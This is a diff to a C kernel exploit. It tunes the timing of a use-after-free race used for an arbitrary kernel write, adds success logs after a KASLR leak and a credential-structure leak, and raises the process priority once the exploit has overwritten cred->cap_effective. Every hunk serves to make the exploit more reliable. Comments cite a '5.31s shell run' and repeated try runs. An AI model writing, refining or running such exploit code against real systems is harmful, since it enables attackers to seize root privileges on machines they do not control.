@@ -1754,17 +1754,64 @@ static int do_stage_b_write(uint64_t slide, uint64_t target, uint32_t delta,
     };
     static const uint64_t leads[3] = { 0, 10000, 30000 };
     static const uint64_t qlags[2] = { 0, 2000 };
+    struct sb_timing_cfg {
+        unsigned int dv;
+        uint64_t lv;
+        uint64_t qv;
+    };
+    /* Empirically best Stage B timings from the 5.31s shell run and the
+     * two later 31-try runs: (delay, lead, qlag) = (28,0,2000),
+     * (16,30000,0), (32,10000,2000), (18,30000,0) and the three
+     * lead=30000/10000 configs below.  Trying these first for each write
+     * avoids most of the blind cycle through known-poor entries. */
+    static const struct sb_timing_cfg pref[] = {
+        { 28, 0, 2000 },
+        { 16, 30000, 0 },
+        { 32, 10000, 2000 },
+        { 18, 30000, 0 },
+        { 28, 30000, 0 },
+        { 32, 30000, 0 },
+        { 24, 10000, 0 },
+    };
+    struct sb_timing_cfg order[66];
+    unsigned int norder = 0, pi, oi, oj;
+    unsigned int npref = (unsigned int)(sizeof(pref) / sizeof(pref[0]));
     struct stage_b sb;
     unsigned int trial;
 
     sb_log("[*] write: %s target=%#" PRIx64 " delta=%#x\n", name, target,
            delta);
-    for (trial = 0; trial < 64U && !stopping(); trial++) {
-        unsigned int idx = (g_sb_timing++ * 53U) % 66U; /* stride coprime */
+    for (pi = 0; pi < npref; pi++)
+        order[norder++] = pref[pi];
+    for (oi = 0; oi < 66U; oi++) {
+        unsigned int idx = (oi * 53U) % 66U; /* stride coprime */
+        struct sb_timing_cfg c = {
+            dly[idx % 11U],
+            leads[(idx / 11U) % 3U],
+            qlags[(idx / 33U) % 2U],
+        };
+        int dup = 0;
+
+        for (oj = 0; oj < norder; oj++) {
+            if (order[oj].dv == c.dv && order[oj].lv == c.lv &&
+                order[oj].qv == c.qv) {
+                dup = 1;
+                break;
+            }
+        }
+        if (!dup)
+            order[norder++] = c;
+    }
+    if (norder != 66U) {
+        sb_log("VERIFY_FAIL SB timing order n=%u\n", norder);
+        return 0;
+    }
+    sb_log("[*] SB timing order: %u preferred then legacy cycle\n", npref);
+    for (trial = 0; trial < norder && !stopping(); trial++) {
         unsigned int slot = 400U + ((g_sb_slot++) % 891U);
-        unsigned int dv = dly[idx % 11U];
-        uint64_t lv = leads[(idx / 11U) % 3U];
-        uint64_t qv = qlags[(idx / 33U) % 2U];
+        unsigned int dv = order[trial].dv;
+        uint64_t lv = order[trial].lv;
+        uint64_t qv = order[trial].qv;
         uint64_t vv = 0;
         int rc;
 
@@ -2216,6 +2263,9 @@ int main(int argc, char **argv)
                            },
                            filter, oc, mc, vc, qc, &slide)) {
             leaked = true;
+            sb_log("[*] leak success i=%u delay=%u lead=%" PRIu64
+                   " qlag=%" PRIu64 " vlag=%" PRIu64 "\n",
+                   i, delay, lead, qlag, vlag);
             break;
         }
     }
@@ -2284,6 +2334,9 @@ int main(int argc, char **argv)
             if (run_cred_leak_stage(&clst, &rcfg, filter, oc, mc, vc, qc,
                                     &cred)) {
                 got_cred = true;
+                sb_log("[*] cred leak success i=%u delay=%u lead=%" PRIu64
+                       " qlag=%" PRIu64 " vlag=%" PRIu64 "\n",
+                       i, delay, lead, qlag, vlag);
                 break;
             }
         }
@@ -2372,6 +2425,18 @@ int main(int argc, char **argv)
                 pause();
         }
         sb_log("[+] write ok: cred->cap_effective.lo\n");
+    }
+    /* We now have CAP_SYS_NICE in the low effective word.  Raise the
+     * exploit thread's priority so the remaining timing-sensitive UAF
+     * attempts are not preempted by incidental foreground/background
+     * work.  Newly created race threads inherit this nice value. */
+    {
+        errno = 0;
+        if (setpriority(PRIO_PROCESS, 0, -20) == 0)
+            sb_log("[+] priority nice=-20\n");
+        else
+            sb_log("[*] setpriority(-20) failed errno=%d; continuing\n",
+                   errno);
     }
     if (ensure_tracefs() != 0) {
         for (;;)
